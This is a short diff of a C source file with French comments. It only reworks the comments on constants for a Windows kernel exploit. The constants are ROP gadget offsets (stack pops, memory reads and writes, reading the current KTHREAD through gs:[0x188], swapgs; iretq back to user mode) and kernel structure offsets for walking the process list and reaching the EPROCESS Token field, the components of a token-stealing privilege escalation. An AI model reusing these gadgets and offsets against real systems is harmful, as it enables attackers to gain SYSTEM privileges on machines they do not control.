@@ -21,29 +21,29 @@
 
 // a la moindre mise a jour = programme non fonctonelle donc il crashera 
 
-#define OFFSET_POP_RCX           0x257e2a   // pop rcx depile 8 octet
-#define OFFSET_POP_RAX           0x20c2e0   // pop rax depile 8 octet
-#define OFFSET_MOV_RAX_RCX       0x46a5bc   // mov rax, [rcx]
-#define OFFSET_MOV_RAX_RAX       0x245736   // mov rax, [rax]
-#define OFFSET_SUB_RAX_RCX       0x43303e   // sub rax, rcx
-#define OFFSET_ADD_RAX_0x10      0x70ceeb   // add rax, 0x10; ret
-#define OFFSET_ADD_RAX_0x78      0xbb84e1   // add rax, 0x78; ret
-#define OFFSET_ADD_RAX_0xb0      0x36fdb5   // add rax, 0xb0; ret
-#define OFFSET_MOV_RDX_RAX       0x208fb4   // mov rdx, rax; add rsp, 0x18; ret
-#define OFFSET_MOV_RDX_RAX_RET   0x43f5ed   // mov [rdx], rax; ret
-#define OFFSET_MOV_GS_RAX        0x41c4e0   // mov rax, gs:[0x188]; ret
-#define OFFSET_MOV_RCX_RAX       0x2b5716   // mov [rcx], rax; ret
-#define OFFSET_MOV_DWORD_RDX_EAX 0x6a5e15   // add al, 9; mov [rdx], eax; ret
-#define OFFSET_SWAPGS_IRETQ      0x6aa813   // swapgs; iretq
+#define OFFSET_POP_RCX           0x257e2a   // _____________________________________________pop rcx depile 8 octet
+#define OFFSET_POP_RAX           0x20c2e0   // _____________________________________________pop rax depile 8 octet
+#define OFFSET_MOV_RAX_RCX       0x46a5bc   // mov rax, [rcx]_______________________________Lecture 8 octets : rax → [rcx]
+#define OFFSET_MOV_RAX_RAX       0x245736   // mov rax, [rax]_______________________________Lecture 8 octets : rax → [rax]
+#define OFFSET_SUB_RAX_RCX       0x43303e   // sub rax, rcx_________________________________Soustraction : rax - rcx
+#define OFFSET_ADD_RAX_0x10      0x70ceeb   // add rax, 0x10; ret___________________________addition : rax + 0x10
+#define OFFSET_ADD_RAX_0x78      0xbb84e1   // add rax, 0x78; ret___________________________addition : rax + 0x78
+#define OFFSET_ADD_RAX_0xb0      0x36fdb5   // add rax, 0xb0; ret___________________________addition : rax + 0xb0
+#define OFFSET_MOV_RDX_RAX       0x208fb4   // mov rdx, rax; add rsp, 0x18; ret_____________copie : rax → rdx / decalage (24 octets) : RSP + 0x18
+#define OFFSET_MOV_RDX_RAX_RET   0x43f5ed   // mov [rdx], rax; ret__________________________Ecriture 8 octets : rax → [rdx]
+#define OFFSET_MOV_GS_RAX        0x41c4e0   // mov rax, gs:[0x188]; ret_____________________Lecture 8 octets : rax → KTHREAD courant
+#define OFFSET_MOV_RCX_RAX       0x2b5716   // mov [rcx], rax; ret__________________________Écriture 8 octets : rax → [rcx]
+#define OFFSET_MOV_DWORD_RDX_EAX 0x6a5e15   // add al, 9; mov [rdx], eax; ret_______________addition : al (1 octet) + 9 / Ecriture 4 octets : eax → [rdx]
+#define OFFSET_SWAPGS_IRETQ      0x6aa813   // swapgs; iretq________________________________Retour Ring 3 (user normal)
 
 // Offsets structures kernel dan Winbdg 
 
-#define PsActiveProcessHead            0xF05980 // l'en tete des processus 
-#define OFFSET_ACTIVE_PROCESS_LINKS    0x1d8
-#define OFFSET_EPROCESS_TOKEN          0x248 // champ token eprocess 
-#define OFFSET_KTHREAD_APC_PROCESS     0xb8
-#define OFFSET_KTHREAD_APC_DISABLE     0x1e4
-#define OFFSET_KTHREAD_CURRENT         0x188
+#define PsActiveProcessHead          0xF05980 // Adresse de la liste des processus actifs
+#define OFFSET_ACTIVE_PROCESS_LINKS  0x1d8   // Décalage du lien de processus dans EPROCESS
+#define OFFSET_EPROCESS_TOKEN        0x248   // Décalage du champ Token dans EPROCESS
+#define OFFSET_KTHREAD_APC_PROCESS   0xb8    // Décalage du champ ApcState.Process dans KTHREAD
+#define OFFSET_KTHREAD_APC_DISABLE   0x1e4   // Décalage du champ KernelApcDisable dans KTHREAD
+#define OFFSET_KTHREAD_CURRENT       0x188   // Décalage du champ KTHREAD dans KPCR via GS
 
 static char *buff_ptr = NULL;  
 
